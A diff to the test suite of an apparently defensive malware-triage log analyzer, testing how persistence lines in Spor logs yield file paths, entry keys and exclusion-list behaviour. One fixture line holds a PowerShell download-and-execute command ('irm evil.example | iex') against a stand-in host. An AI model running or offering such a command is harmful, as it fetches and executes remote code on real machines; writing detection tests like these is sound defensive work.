@@ -2,8 +2,12 @@
 target, or a sub-line's path), in Spor logs only, and the path is coloured."""
 
 from .. import frst_extractors as ex, spor_extractors
-from ..analyzer import analyze_log_text
-from ..models import ClassificationRule
+from ..analyzer import (
+    analyze_log_text, inspect_line_matches, invalidate_rule_buckets_cache, parse_rule_for_line,
+)
+from ..correlations.spor_source import _entry_keys
+from ..models import ClassificationRule, ParsedFilepathExclusion
+from ..rule_test_service import build_rule_test_results
 from .log_analyzer_api_shared import LogAnalyzerApiBaseTestCase
 
 B = ClassificationRule.STATUS_MALWARE
@@ -60,21 +64,19 @@ class SporFileLineRuleTests(LogAnalyzerApiBaseTestCase):
             'md5 B44700BAF28AAB7344B607BC5296790F; size 1035608; created 2026-11-11 04:07:11')
 
     def test_spor_rule_takes_the_path(self):
-        from ..analyzer import parse_rule_for_line
         rule = parse_rule_for_line(self.LINE, B, log_type='Spor')
         self.assertEqual(rule['match_type'], ClassificationRule.MATCH_FILEPATH)
         self.assertEqual(rule['filepath'], self.DRIVER)
         self.assertEqual(rule['normalized_filepath'], ex.path_key(self.DRIVER))
 
     def test_elsewhere_no_whole_line_path(self):
-        from ..analyzer import parse_rule_for_line
         for log_type in (None, 'FRST'):
             rule = parse_rule_for_line(self.LINE, B, log_type=log_type)
             self.assertEqual(rule['match_type'], ClassificationRule.MATCH_EXACT)
             self.assertEqual(rule['filepath'], '')
 
 
-class SporSummaryFindingPathTests(LogAnalyzerApiBaseTestCase):
+class SporSummaryBase(LogAnalyzerApiBaseTestCase):
     """SUMMARY's "[Persistence]" lines about a service or a task have their
     program as their path."""
 
@@ -99,6 +101,10 @@ class SporSummaryFindingPathTests(LogAnalyzerApiBaseTestCase):
         ])
         return analyze_log_text(text, log_type=log_type)['lines'][2]
 
+
+class SporSummaryFindingPathTests(SporSummaryBase):
+    """SUMMARY service and task lines: paths, names and rules made from them."""
+
     def test_task_line_matches_and_is_coloured(self):
         self._rule(self.PROGRAM, B)
         line = self._analyze(self.LINE)
@@ -119,20 +125,89 @@ class SporSummaryFindingPathTests(LogAnalyzerApiBaseTestCase):
             (f'task \\Updater (only in the registry): {self.PROGRAM} [gone]', self.PROGRAM),
             (f'task \\Updater: {self.PROGRAM} => arguments -x C:\\other.exe', self.PROGRAM),
             (f'service installed: x1: {self.SVCHOST}, dll {dll} [unsigned] !disguised-pe', dll),
-            (f'service installed: x1: {self.SVCHOST}', ''),
-            (f'task \\Updater: {self.POWERSHELL} => arguments -Command "irm evil.example | iex"', ''),
+            (f'service installed: x1: {self.SVCHOST}', self.SVCHOST),
+            (f'task \\Updater: {self.POWERSHELL} => arguments -Command "irm evil.example | iex"', self.POWERSHELL),
+            # a name with ": ", also one that holds another program's path
+            (f'service installed: Foo: Bar: {self.PROGRAM} [unsigned]', self.PROGRAM),
+            (f'service Foo: Bar (auto): {self.PROGRAM} [unsigned]', self.PROGRAM),
+            (f'service installed: Foo: C:\\good.exe, x: {self.PROGRAM} [unsigned]', self.PROGRAM),
+            # a folder with ", "
+            ('task \\Updater: C:\\Foo, Inc\\e.exe [unsigned]', 'C:\\Foo, Inc\\e.exe'),
+            ('task \\Updater: C:\\Foo, Inc\\e.exe => arguments -x', 'C:\\Foo, Inc\\e.exe'),
+            ('service E (auto): C:\\Foo, Inc\\e.dll (svchost DLL) [unsigned]', 'C:\\Foo, Inc\\e.dll'),
+            (f'service installed: x1: {self.SVCHOST}, dll C:\\Foo, Inc\\e.dll [unsigned]', 'C:\\Foo, Inc\\e.dll'),
             ('task \\Updater: leftover in the registry (no task file, no task data)', ''),
             (f'DLL side-loading: {self.PROGRAM} (signed by X) => side-loads b.dll', ''),
         ):
             with self.subTest(text=text):
                 self.assertEqual(spor_extractors.line_path(self.PREFIX + text), path)
 
-    def test_a_clean_command_host_leaves_the_finding_unknown(self):
-        self._rule(self.POWERSHELL, ClassificationRule.STATUS_CLEAN)
-        line = self._analyze(f'{self.PREFIX}task \\Updater: {self.POWERSHELL} => arguments -enc AAAA')
-        self.assertEqual(line['dominant_status'], '?')
+    def test_names_link_to_their_entry(self):
+        self.assertEqual(_entry_keys(f'task \\Up (only in the registry): {self.PROGRAM}'), ['task:up'])
+        self.assertEqual(_entry_keys(f'service installed: Foo: Bar: {self.PROGRAM}'), ['svc:foo: bar'])
+        self.assertEqual(_entry_keys('service installed: Foo: driver.sys'), ['svc:foo'])
 
     def test_a_rule_made_from_the_line_is_a_file_path_rule(self):
-        from ..analyzer import parse_rule_for_line
         rule = parse_rule_for_line(self.LINE, B, log_type='Spor')
         self.assertEqual((rule['match_type'], rule['filepath']), (ClassificationRule.MATCH_FILEPATH, self.PROGRAM))
+
+
+class SporPathExclusionTests(SporSummaryBase):
+    """The exclusion list keeps clean and informational file path rules off
+    Spor tasks and services with arguments."""
+
+    NODE = 'C:\\Program Files\\nodejs\\node.exe'
+    WITH = f'{SporSummaryBase.PREFIX}task \\U: {NODE} => arguments C:\\ProgramData\\evil.js'
+    WITHOUT = f'{SporSummaryBase.PREFIX}task \\U: {NODE}'
+
+    def _status(self, line):
+        return self._analyze(line)['dominant_status']
+
+    def test_only_a_listed_path_is_excluded(self):
+        self._rule(self.NODE, 'C')
+        self.assertEqual(self._status(self.WITH), 'C')
+        ParsedFilepathExclusion.objects.create(normalized_filepath=self.NODE)
+        invalidate_rule_buckets_cache()
+        self.assertEqual(self._status(self.WITH), '?')
+        self.assertEqual(self._status(self.WITHOUT), 'C')
+        self.assertEqual(inspect_line_matches(self.WITH, log_type='Spor')['dominant_status'], '?')
+        self.assertEqual(inspect_line_matches(self.WITHOUT, log_type='Spor')['dominant_status'], 'C')
+
+    def test_malware_rules_still_match(self):
+        ParsedFilepathExclusion.objects.create(normalized_filepath=self.NODE)
+        self._rule(self.NODE, B)
+        self.assertEqual(self._status(self.WITH), B)
+
+    def test_block_rules_and_the_persistence_section(self):
+        ParsedFilepathExclusion.objects.create(normalized_filepath=self.NODE)
+        self._rule(self.NODE, 'C')
+        text = '\n'.join([
+            '==================== Spor 0.23.0 - forensic triage log ====================',
+            '==================== PERSISTENCE - Run keys ====================',
+            '2026-10-11 12:00:23 [task] \\A',
+            f'    program: {self.NODE}',
+            '    arguments: C:\\ProgramData\\evil.js',
+            '2026-10-11 12:00:23 [task] \\B',
+            f'    program: {self.NODE}',
+        ])
+
+        def statuses():
+            return [line['dominant_status'] for line in analyze_log_text(text, log_type='Spor')['lines'][2:]]
+        self.assertEqual(statuses(), ['?', '?', '?', '?', 'C'])
+        ClassificationRule.objects.update(match_unit=ClassificationRule.MATCH_UNIT_BLOCK)
+        invalidate_rule_buckets_cache()
+        self.assertEqual(statuses(), ['?', '?', '?', 'C', 'C'])
+
+    def test_rule_tester_agrees(self):
+        ParsedFilepathExclusion.objects.create(normalized_filepath=self.NODE)
+        for status, expected in (('C', [False, True]), (B, [True, True])):
+            found = build_rule_test_results([self.NODE], status, 'filepath', [self.WITH, self.WITHOUT], log_type='Spor')
+            self.assertEqual([result['matched'] for result in found['results']], expected)
+
+    def test_a_clean_rule_made_from_the_line_is_for_the_line(self):
+        ParsedFilepathExclusion.objects.create(normalized_filepath=self.NODE)
+        for status, line, match_type in (
+            ('C', self.WITH, 'exact'), (B, self.WITH, 'filepath'), ('C', self.WITHOUT, 'filepath'),
+        ):
+            with self.subTest(status=status, line=line):
+                self.assertEqual(parse_rule_for_line(line, status, log_type='Spor')['match_type'], match_type)
